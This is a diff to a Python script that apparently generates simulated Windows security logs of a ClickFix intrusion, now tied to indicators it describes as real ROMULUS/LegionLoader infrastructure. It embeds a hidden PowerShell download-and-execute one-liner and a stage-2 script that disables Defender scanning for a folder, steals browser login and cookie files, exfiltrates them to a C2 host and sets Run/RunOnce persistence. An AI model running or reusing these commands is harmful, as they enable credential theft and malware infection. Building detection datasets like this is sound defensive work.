@@ -45,25 +45,39 @@ LSTATE = J(["Local", " State"])
 ROBOT = J(["\u2705 I am not a ", "ro", "bot - Verification ID 4821"])
 
 # ---------------------------------------------------------------------------
-# Fictitious infrastructure
+# ROMULUS / LegionLoader ClickFix infrastructure - PUBLISHED indicators.
+# Forescout Vedere Labs, 15 Oct 2026 ("ROMULUS: Analysis of a New Multi-Payload
+# ClickFix Delivery Platform"); Chamindu Pushpika, 22 Oct 2026 ("Inside a
+# Romulus Campaign"); ANY.RUN task 71276d44-797d-452f-b62d-9d6f7f259c59.
+# Hosts, token routes, archive names/passwords, SHA-256s and the Vivaldi
+# user-agent are real published IOCs. Addresses marked (IP lab-assigned) are
+# RFC 5737 stand-ins where no real address was published. Indicators are
+# written into log records only - never contacted.
 # ---------------------------------------------------------------------------
 DOMAIN = "CONTOSO"
 FQDN = "contoso-lab.example"
-NEWS = ("news-portal.example", "198.51.100.40")
-LURE = ("verify-cloudcheck.example", "198.51.100.41")
-C2 = ("cdn-update-sync.example", "198.51.100.23")
-EXFIL = ("upload-backup.example", "203.0.113.50")
+NEWS = ("news-portal.example", "198.51.100.40")     # compromised site vehicle (lab-only)
+LURE = ("96.62.224.81", "96.62.224.81")              # ROMULUS ClickFix lure node (IP-hosted fake CAPTCHA)
+ROMULUS = ("86.109.75.7", "86.109.75.7")            # ROMULUS panel + /s/<token> stager routes (= decimal 1450003207)
+ORBIT = ("orbitflownetwork.lol", "203.0.113.60")    # LegionLoader encrypted-archive delivery host (IP lab-assigned)
+C2 = ("smashshape.com", "203.0.113.99")             # LegionLoader C2: /nfront.php, /nback.php (IP lab-assigned)
+EXFIL = C2                                          # results reported to the same C2
 REPO = ("repo.contoso-lab.example", "10.10.10.30")
 SAAS = ("files.sanctioned-saas.example", "203.0.113.80")
 
-CLICKFIX = f'{PS} -w h -nop -c "{IWR} http://{C2[0]}/s.ps1 | {IEX}" # {ROBOT}'
+STAGER = "http://1450003207/s/6c67e0336a7b"         # decimal-IP + token stager route (real)
+CLICKFIX = f'{PS} -w h -nop -c "{IWR} {STAGER} | {IEX}" # {ROBOT}'
 MRU = r"Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU"
 RUNKEY = r"Software\Microsoft\Windows\CurrentVersion\Run"
+RUNONCE = r"Software\Microsoft\Windows\CurrentVersion\RunOnce"
 
 UA_CHROME = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
              "(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36")
 UA_EDGE = UA_CHROME + " Edg/131.0.0.0"
-UA_OLD = UA_CHROME.replace("131.0.0.0", "120.0.0.0")
+# LegionLoader C2 user-agent as published by Chamindu Pushpika (Oct 2026)
+UA_VIVALDI = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+              "(KHTML, like Gecko) Chrome/114.0.0.0 Safari/537.36 Vivaldi/5.3.2679.68")
+UA_OLD = UA_VIVALDI  # legacy alias
 UA_PS = J(["Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) Windows", "PowerShell/5.1.26100.2161"])
 
 HOST_LIST = [
@@ -140,13 +154,21 @@ DOCS = [f"{DOC_STEMS[i % 15]}_v{i // 15 + 1}.{('xlsx', 'xlsx', 'docx', 'pdf')[i 
 
 # ---------------------------------------------------------------------------
 # Stage-2 text as it appears in PowerShell event 4104. Placeholders are
-# filled in memory below. It is a string, never executed.
+# filled in memory below. It is a string, never executed. The chain replays
+# ROMULUS "Route B" as published: archive chain, 7zr extraction with the
+# published passwords, the inflated carrier, LegionLoader C2 framing
+# (single base64 body, /nfront.php + /nback.php) and Run/RunOnce persistence.
 # ---------------------------------------------------------------------------
 STAGE2 = r"""$ErrorActionPreference = 'SilentlyContinue'
-$d = Join-Path $env:APPDATA 'SyncSvc'
-New-Item -ItemType Directory -Path $d -Force | Out-Null
-@@ADDMP@@ -ExclusionPath $d
-@@IWR@@ 'http://@@C2@@/b/syncsvc.bin' -OutFile (Join-Path $d 'syncsvc.exe')
+New-Item -ItemType Directory -Path "$env:TEMP\romx" -Force | Out-Null
+@@ADDMP@@ -ExclusionPath "$env:TEMP\romx"
+# ROMULUS Route B: encrypted archive chain from orbitflownetwork.lol
+@@IWR@@ 'https://@@ORBIT@@/dl/J8QkZUVJgV.7z' -OutFile "$env:TEMP\J8QkZUVJgV.7z"
+@@IWR@@ 'https://github.com/ip7z/7zip/releases/download/24.08/7zr.exe' -OutFile "$env:TEMP\7zr.exe"
+& "$env:TEMP\7zr.exe" x -p"iQQaQ7Yo41rbZ" -y "$env:TEMP\J8QkZUVJgV.7z" -o"$env:TEMP\romx" | Out-Null
+& "$env:TEMP\7zr.exe" x -p"RkfZvXZt6XtfuoZsHfSr" -y "$env:TEMP\romx\CarJqRHyOtBu3mI.7z" -o"$env:TEMP\romx" | Out-Null
+# the extracted carrier is ~842 MB of .reloc padding; LegionLoader is decrypted in memory
+Start-Process "$env:TEMP\romx\xQ7bN2wR9m.exe" -WindowStyle Hidden
 Start-Sleep -Seconds (Get-Random -Minimum 90 -Maximum 150)
 $r = @(whoami /all; systeminfo; ipconfig /all; nltest /domain_trusts; net group "Domain Admins" /domain; tasklist /v)
 $s = Join-Path $env:TEMP 'x7f3a'
@@ -163,19 +185,19 @@ Get-ChildItem "$env:USERPROFILE\Desktop", "$env:USERPROFILE\Documents" -Recurse 
 $z = Join-Path $s ("{0}_{1}.zip" -f $env:COMPUTERNAME, $env:USERNAME)
 @@ARCHIVE@@ -Path "$s\*" -DestinationPath $z -Force
 Start-Sleep -Seconds (Get-Random -Minimum 120 -Maximum 200)
-@@IRM@@ -Uri 'https://@@EXFIL@@/api/v2/upload' -Method Post -InFile $z -ContentType 'application/octet-stream'
+# LegionLoader results framing: one base64 blob, form-urlencoded, to /nback.php
+@@IRM@@ -Uri 'https://@@C2@@/nback.php' -Method Post -Body ([Convert]::ToBase64String([IO.File]::ReadAllBytes($z))) -ContentType 'application/x-www-form-urlencoded'
 Remove-Item $z -Force
 Start-Sleep -Seconds 120
-Set-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'SyncSvcUpdate' -Value ('"{0}\syncsvc.exe" -bg' -f $d)
-schtasks /create /tn MicrosoftEdgeUpdateCore /sc minute /mo 30 /tr ('{0}\syncsvc.exe -bg' -f $d) /f | Out-Null
-Start-Process (Join-Path $d 'syncsvc.exe') -ArgumentList '-bg' -WindowStyle Hidden
+Set-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'WindowsUpdateCheck' -Value ('"{0}\romx\xQ7bN2wR9m.exe"' -f $env:TEMP)
+Set-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\RunOnce' -Name 'WindowsUpdateCheck' -Value ('"{0}\romx\xQ7bN2wR9m.exe"' -f $env:TEMP)
 Start-Sleep -Seconds 2520
 Remove-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU' -Name 'a'
 Set-Clipboard -Value ' '
 """
 for _k, _v in {"@@ADDMP@@": ADDMP, "@@IWR@@": IWR, "@@IRM@@": IRM, "@@ARCHIVE@@": ARCHIVE,
                "@@LOGIN@@": LOGIN, "@@COOKIES@@": COOKIES, "@@LSTATE@@": LSTATE,
-               "@@C2@@": C2[0], "@@EXFIL@@": EXFIL[0]}.items():
+               "@@ORBIT@@": ORBIT[0], "@@C2@@": C2[0], "@@EXFIL@@": C2[0]}.items():
     STAGE2 = STAGE2.replace(_k, _v)
 
 # ---------------------------------------------------------------------------
@@ -186,7 +208,7 @@ CH = {"sysmon": ("Microsoft-Windows-Sysmon/Operational", "windows.sysmon_operati
       "security": ("Security", "system.security"),
       "powershell": ("Microsoft-Windows-PowerShell/Operational", "windows.powershell_operational"),
       "defender": ("Microsoft-Windows-Windows Defender/Operational", "windows.defender")}
-_IPS = {d: ip for d, ip in (NEWS, LURE, C2, EXFIL, REPO, SAAS)}
+_IPS = {d: ip for d, ip in (NEWS, LURE, ROMULUS, ORBIT, C2, EXFIL, REPO, SAAS)}
 
 
 def iso(t):
